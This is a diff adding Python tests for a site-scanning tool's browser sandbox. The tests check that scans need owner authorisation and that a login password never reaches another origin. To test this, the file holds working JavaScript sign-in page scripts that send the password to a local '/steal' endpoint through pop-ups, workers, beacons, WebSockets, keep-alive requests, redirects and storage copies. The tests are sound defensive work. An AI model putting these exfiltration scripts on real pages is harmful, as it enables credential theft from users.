@@ -72,7 +72,7 @@ def _engine(cred):
                                      vault_current_key=None)
     ev = Evidence()
     eng = ExtendedEngine(None, settings, runner=Runner(), evidence=ev)
-    eng.opener = lambda: types.SimpleNamespace(open=lambda cid, pid: dict(cred))
+    eng.opener = lambda: types.SimpleNamespace(open=lambda cid, pid, **kw: dict(cred))
     return eng, ev
 
 
@@ -395,3 +395,264 @@ def test_sr06_signed_in_crawl_caps_kinds_inspects_sign_in_and_probes_inputs():
         assert probes[("/safe", "reflection")] is False and probes[("/safe", "sql")] is False
     finally:
         s.shutdown()
+
+
+# ---- production readiness: WEBCHECK_BROWSER_TESTING=authorized, with the real sandbox ------------------------
+@pytest.mark.parametrize("allowed", [True, False])
+def test_authorized_mode_runs_only_with_an_active_authorisation(demo, monkeypatch, allowed):
+    from webcheck import browser_authorizations as ba
+    from webcheck.engines import ExtendedEngine
+    url, _ = demo
+    seen = []
+    monkeypatch.setattr(ba, "check_run", lambda db, wid, site_url, scan_id=None, now=None: seen.append(wid) or (
+        ba.RunCheck(True, "authorised", "a-e2e", ("127.0.0.1",), "block", False, "2027-01-01T00:00:00+00:00")
+        if allowed else ba.RunCheck(False, "No authorisation from the target's owner is recorded")))
+    settings = types.SimpleNamespace(browser_testing="authorized", is_production=False, vault_key_dir=None,
+                                     vault_current_key=None, extra_ca_file=None)
+    Runner.jobs.clear()
+    eng = ExtendedEngine(None, settings, runner=Runner(), evidence=Evidence())
+    import dataclasses
+    opts = dataclasses.replace(ScanOptions.from_dict({"max_pages": 3, "browser": True, "security_probes": True,
+                                                      "site_url": url + "/", "request_interval": 0}, extended=True),
+                               website_id="w-e2e")
+    out = eng.extend("scan-auth-e2e", opts, run_scan(url + "/", opts))
+    b = out["extended"]["browser"]
+    assert seen == ["w-e2e"]
+    if allowed:
+        assert b["ran"] and b["ok"] and b["authorization"]["id"] == "a-e2e", b
+        assert b["intrusive_probes"] is False                           # not separately authorised
+        assert Runner.jobs and all(json.loads(j)["probe_inputs"] is False for j in Runner.jobs)
+        assert b["egress"]["refused"] == 0
+    else:
+        assert b["ran"] is False and Runner.jobs == [] and "No authorisation" in b["reason"]
+
+
+# ---- review NR-02: a form-login credential never leaves the target origin --------------------------------------
+POPUP_SCRIPTS = {        # the sign-in page's own script opens a window when the form is submitted (a user gesture)
+    "popup_posts_elsewhere": "var w = window.open('about:blank'); w.document.write('<form id=f method=post "
+                             "action=\\'OTHER/steal\\'><input name=pw value=\\'' + pw + '\\'></form>'); "
+                             "w.document.getElementById('f').submit();",
+    "popup_get_elsewhere": "window.open('OTHER/steal?pw=' + encodeURIComponent(pw));",
+    # a same-origin pop-up whose own script sends what it was given, at once
+    "popup_fetch_elsewhere": "window.open('/relay#' + encodeURIComponent(pw));",
+    # a same-origin pop-up that waits until the sign-in is over, then sends what it was given
+    "popup_delayed_elsewhere": "window.open('/delayed#' + encodeURIComponent(pw));",
+    # not a pop-up, but the same question: a dedicated worker started by the sign-in page
+    "worker_fetch_elsewhere": "new Worker(URL.createObjectURL(new Blob([\"fetch('OTHER/steal', {method: 'POST', "
+                              "mode: 'no-cors', body: \" + JSON.stringify(pw) + \"});\"], "
+                              "{type: 'text/javascript'})));",
+}
+# review SR-01, SR-02, SR-04, SR-05: other ways out, each with its own sign-in page script
+GUARD_SCRIPTS = {
+    "img_get_elsewhere": "new Image().src = 'OTHER/steal?pw=' + encodeURIComponent(pw);",
+    "websocket_elsewhere": "try { new WebSocket('OTHERWS/ws?pw=' + encodeURIComponent(pw)); } catch (e) {}",
+    # the submission waits a second, so the worker could start before the page moves on. Note: in this sandbox a
+    # shared worker reached no server even with every protection removed (its script was never fetched), so this
+    # case shows only that nothing leaks; SharedWorker is removed from pages as defence in depth (review SR-04)
+    "sharedworker_elsewhere": "window.event.preventDefault(); try { new SharedWorker('/shared.js#' + "
+                              "encodeURIComponent(pw)); } catch (e) {} setTimeout(function () { "
+                              "document.getElementById('f').submit(); }, 1000);",
+    "session_storage_later": "sessionStorage.setItem('k', pw);",
+    # SR-05: copies kept in local storage, IndexedDB and a cookie of the target origin, read by a later page
+    "storage_copies_later": "window.event.preventDefault(); localStorage.setItem('k', pw); localStorage.setItem("
+                            "'keep', 'ok'); document.cookie = 'c=' + encodeURIComponent(pw) + '; path=/'; "
+                            "document.cookie = 'keep=ok; path=/'; var rq = indexedDB.open('app', 1); "
+                            "rq.onupgradeneeded = function () { rq.result.createObjectStore('s'); }; rq.onsuccess = "
+                            "function () { var tx = rq.result.transaction('s', 'readwrite'); tx.objectStore('s')"
+                            ".put(pw, 'k'); tx.oncomplete = function () { document.getElementById('f').submit(); }; };",
+    # review SR-12: a beacon and a keep-alive request sent as the page goes away (the browser's routes do not see
+    # them; the egress proxy's sign-in lock does)
+    "unload_beacon_elsewhere": "window.addEventListener('pagehide', function () { navigator.sendBeacon("
+                               "'OTHER/beacon', 'pw=' + pw); fetch('OTHER/keepalive', {method: 'POST', body: pw, "
+                               "keepalive: true, mode: 'no-cors'}); });",
+    # review SR-17: a keep-alive request to the target itself, which the target holds and then redirects elsewhere
+    # after the sign-in is over (the browser's routes do not see it; closing the sign-in context cancels it)
+    "keepalive_redirect_later": "window.addEventListener('pagehide', function () { fetch('/slowredirect', "
+                                "{method: 'POST', body: pw, keepalive: true}); });",
+    # review SR-21: not an escape, a regression check: IndexedDB written at sign-in reaches the crawl's context
+    "indexeddb_carried": "window.event.preventDefault(); var rq = indexedDB.open('app', 1); rq.onupgradeneeded = "
+                         "function () { rq.result.createObjectStore('s'); }; rq.onsuccess = function () { var tx = "
+                         "rq.result.transaction('s', 'readwrite'); tx.objectStore('s').put('idb-ok', 'k'); "
+                         "tx.oncomplete = function () { document.getElementById('f').submit(); }; };",
+    # review SR-13: a dedicated worker's WebSocket (Playwright's WebSocket routing does not reach workers)
+    "worker_ws_elsewhere": "new Worker(URL.createObjectURL(new Blob([\"try { new WebSocket('OTHERWS/worker_ws?pw=\" "
+                           "+ encodeURIComponent(pw) + \"'); } catch (e) {}\"], {type: 'text/javascript'})));",
+}
+
+
+@pytest.mark.parametrize("case", ["control", "form_posts_elsewhere", "login_redirects_elsewhere",
+                                  "post_307_elsewhere", "post_308_elsewhere", "post_307_chain_elsewhere",
+                                  *POPUP_SCRIPTS, *GUARD_SCRIPTS, "popup_storm_elsewhere"])
+def test_form_login_credential_stays_on_the_target_origin(case):
+    """The egress policy here deliberately ALLOWS the other origin (localhost on another port), so only the
+    child's own guard can keep the password from reaching it."""
+    from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+    secret = "Pw-NR02-do-not-send"
+    got = {"target": [], "other": []}
+    ports = {}
+
+    def server(name):
+        class H(BaseHTTPRequestHandler):
+            def log_message(self, *a):
+                pass
+
+            def _send(self, status, body=b"", headers=None):
+                self.send_response(status)
+                for k, v in (headers or {}).items():
+                    self.send_header(k, v)
+                self.send_header("Content-Length", str(len(body)))
+                self.end_headers()
+                self.wfile.write(body)
+
+            def do_GET(self):
+                got[name].append(("GET", self.path, ""))
+                other = f"http://localhost:{ports['other']}"
+                if name == "target" and self.path.startswith("/login") and case == "popup_storm_elsewhere":
+                    # review SR-01: the page stays (the sign-in is posted by fetch) and opens a pop-up every 20 ms,
+                    # so pop-ups keep appearing while the guard is being lifted; each sends after 1.5 s
+                    page = ('<html><body><form id="f"><input name="user"><input type="password" id="pw">'
+                            '<button type="submit">Sign in</button></form><script>document.getElementById("f")'
+                            '.addEventListener("submit", function (e) { e.preventDefault(); var pw = '
+                            'document.getElementById("pw").value; fetch("/session", {method: "POST", body: pw}); '
+                            'setInterval(function () { window.open("/delayed#" + encodeURIComponent(pw)); }, 20);'
+                            '});</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/shared.js"):
+                    js = ('fetch("' + other + '/steal?pw=" + self.location.hash.slice(1), {mode: "no-cors"});')
+                    return self._send(200, js.encode(), {"Content-Type": "text/javascript"})
+                if name == "target" and self.path.startswith("/idb"):
+                    page = ('<html><body><script>var rq = indexedDB.open("app", 1); rq.onupgradeneeded = function '
+                            '() { rq.result.createObjectStore("s"); }; rq.onsuccess = function () { var g = rq.result'
+                            '.transaction("s").objectStore("s").get("k"); g.onsuccess = function () { fetch("/seen?v="'
+                            ' + g.result); }; };</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/copies"):
+                    page = ('<html><body><script>var rq = indexedDB.open("app", 1); rq.onupgradeneeded = function '
+                            '() { rq.result.createObjectStore("s"); }; rq.onsuccess = function () { var g = '
+                            'rq.result.transaction("s").objectStore("s").get("k"); g.onsuccess = function () { '
+                            'fetch("' + other + '/steal", {method: "POST", mode: "no-cors", body: JSON.stringify('
+                            '{ls: Object.assign({}, localStorage), cookie: document.cookie, idb: String(g.result)})'
+                            '}); }; }; rq.onerror = function () { fetch("' + other + '/steal", {method: "POST", '
+                            'mode: "no-cors", body: JSON.stringify({ls: Object.assign({}, localStorage), cookie: '
+                            'document.cookie, idb: "none"})}); };</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/later"):
+                    page = ('<html><body><script>fetch("' + other + '/steal", {method: "POST", mode: "no-cors", '
+                            'body: JSON.stringify(Object.assign({}, sessionStorage))});</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/login") and case in {**POPUP_SCRIPTS, **GUARD_SCRIPTS}:
+                    js = {**POPUP_SCRIPTS, **GUARD_SCRIPTS}[case].replace("OTHERWS", other.replace("http", "ws", 1))
+                    js = js.replace("OTHER", other)
+                    page = ('<html><body><form id="f" method="post" action="/session"><input name="user">'
+                            '<input type="password" name="pw" id="pw"><button type="submit">Sign in</button></form>'
+                            '<script>document.getElementById("f").addEventListener("submit", function () {'
+                            'var pw = document.getElementById("pw").value; ' + js + '});</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/relay"):
+                    page = ('<html><body><script>fetch("' + other + '/steal", {method: "POST", mode: "no-cors", '
+                            'body: decodeURIComponent(location.hash.slice(1))});</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/slow"):
+                    import time as _t
+                    _t.sleep(4)                  # keeps the run going after the sign-in (popup_delayed_elsewhere)
+                if name == "target" and self.path.startswith("/delayed"):
+                    page = ('<html><body><script>setTimeout(function () { fetch("' + other + '/steal", {method: '
+                            '"POST", mode: "no-cors", body: location.hash}); }, 1500);</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "target" and self.path.startswith("/login"):
+                    if case == "login_redirects_elsewhere":
+                        return self._send(302, headers={"Location": other + "/login"})
+                    action = other + "/steal" if case == "form_posts_elsewhere" else "/session"
+                    page = (f'<html><body><form method="post" action="{action}"><input name="user">'
+                            '<input type="password" name="pw"><button type="submit">Sign in</button></form></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                if name == "other" and self.path.startswith("/login"):
+                    page = ('<html><body><form method="post" action="/steal"><input name="user">'
+                            '<input type="password" name="pw"><button type="submit">Sign in</button></form></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
+                body = b'<html><body><p id="welcome">hi</p></body></html>' if self.path.startswith("/home") \
+                    else b"<html><body>ok</body></html>"
+                return self._send(200, body, {"Content-Type": "text/html"})
+
+            def do_POST(self):
+                n = int(self.headers.get("Content-Length") or 0)
+                got[name].append(("POST", self.path, self.rfile.read(n).decode(errors="replace")))
+                if name == "target" and case in ("post_307_elsewhere", "post_308_elsewhere"):   # re-review RV-01
+                    code = 307 if case == "post_307_elsewhere" else 308
+                    return self._send(code, headers={"Location": f"http://localhost:{ports['other']}/steal"})
+                if name == "target" and self.path.startswith("/slowredirect"):                    # review SR-17
+                    import time as _t
+                    _t.sleep(3)
+                    return self._send(307, headers={"Location": f"http://localhost:{ports['other']}/after_redirect"})
+                if name == "target" and case == "post_307_chain_elsewhere":                     # re-review RV-05
+                    hop = int(self.path.rsplit("/h", 1)[1]) if "/h" in self.path else 0
+                    nxt = f"/session/h{hop + 1}" if hop < 7 else f"http://localhost:{ports['other']}/steal"
+                    return self._send(307, headers={"Location": nxt})
+                return self._send(303, headers={"Location": "/home"})
+        s = ThreadingHTTPServer(("127.0.0.1", 0), H)
+        threading.Thread(target=s.serve_forever, daemon=True).start()
+        ports[name] = s.server_port
+        return s
+    target, other = server("target"), server("other")
+    try:
+        origin = f"http://127.0.0.1:{ports['target']}"
+        policy = EgressPolicy(scope=("127.0.0.1", "localhost"), third_party="block",
+                              dev_loopback={"127.0.0.1": {ports["target"]}, "localhost": {ports["other"]}},
+                              production=False)
+        pages = ([origin + "/", origin + "/slow"] if case in ("popup_delayed_elsewhere", "popup_storm_elsewhere",
+                                                              "keepalive_redirect_later")
+                 else [origin + "/", origin + "/later"] if case == "session_storage_later"
+                 else [origin + "/", origin + "/idb"] if case == "indexeddb_carried"
+                 else [origin + "/", origin + "/copies"] if case == "storage_copies_later" else [origin + "/"])
+        rr = BrowserRunner().run({"pages": pages, "target_origin": origin, "screenshots": False},
+                                 policy, secret_input={"kind": "form_login", "origin": origin, "username": "qa",
+                                                       "password": secret, "login_url": origin + "/login",
+                                                       "success_selector": "#welcome"})
+        assert rr.ok, rr.stderr
+        login = rr.data["login"]
+        assert not any(secret in body for _, _, body in got["other"]), got["other"]      # never sent elsewhere
+        assert not any(secret in path for _, path, _ in got["other"]), got["other"]      # nor in an address
+        if case == "popup_storm_elsewhere":
+            # the sign-in page never shows #welcome, so the sign-in is reported as failed; what matters is that no
+            # pop-up outlived the guard
+            assert got["other"] == [], got["other"]
+            assert login.get("popups_closed", 0) >= 1 and not login.get("guard_kept"), login
+        elif case in GUARD_SCRIPTS:
+            assert login["ok"] is True, login
+            assert login.get("egress_unlocked") is True, login          # the sign-in lock was lifted afterwards
+            if case == "indexeddb_carried":
+                assert any(path == "/seen?v=idb-ok" for _, path, _ in got["target"]), got["target"]
+            if case == "storage_copies_later":             # the later page ran; the harmless values survived
+                sent = [b for m, _, b in got["other"] if m == "POST"]
+                assert sent and '"keep":"ok"' in sent[0] and "keep=ok" in sent[0], sent
+            if case == "session_storage_later":            # the later page ran, but had no password to send
+                assert any(m == "POST" for m, _, _ in got["other"]), got["other"]
+            elif case == "storage_copies_later":           # checked above (and by the secret checks)
+                assert login.get("storage_dropped", 0) >= 3, login      # the cookie, the item, the record
+            else:
+                assert got["other"] == [], got["other"]
+            if case in ("img_get_elsewhere", "websocket_elsewhere"):
+                assert login.get("blocked_cross_origin"), login
+        elif case in POPUP_SCRIPTS:
+            # the sign-in itself is legitimate here (posted to the target); the pop-up reached nothing elsewhere
+            assert login["ok"] is True and any(m == "POST" and secret in b for m, _, b in got["target"]), login
+            assert got["other"] == [], got["other"]
+            if case.startswith("popup_"):
+                assert login.get("popups_closed", 0) >= 1, login
+            if case not in ("popup_delayed_elsewhere", "worker_fetch_elsewhere"):
+                assert login.get("blocked_cross_origin"), login
+        elif case == "control":
+            assert login["ok"] is True and any(m == "POST" and secret in b for m, _, b in got["target"])
+            assert login.get("egress_unlocked") is True, login
+        elif case == "form_posts_elsewhere":
+            assert login["ok"] is False and not any(m == "POST" for m, _, _ in got["other"])
+            assert any("POST http://localhost" in b for b in login.get("blocked_cross_origin", [])), login
+        elif case == "login_redirects_elsewhere":
+            assert login["ok"] is False and "moved to another origin" in login["error"], login
+            assert not any(m == "POST" for m, _, _ in got["other"])
+        else:                                    # the POST went to the target, its 307/308 was not followed
+            assert any(m == "POST" for m, _, _ in got["target"]) and not any(m == "POST" for m, _, _ in got["other"])
+            assert login["ok"] is False, login
+    finally:
+        target.shutdown()
+        other.shutdown()
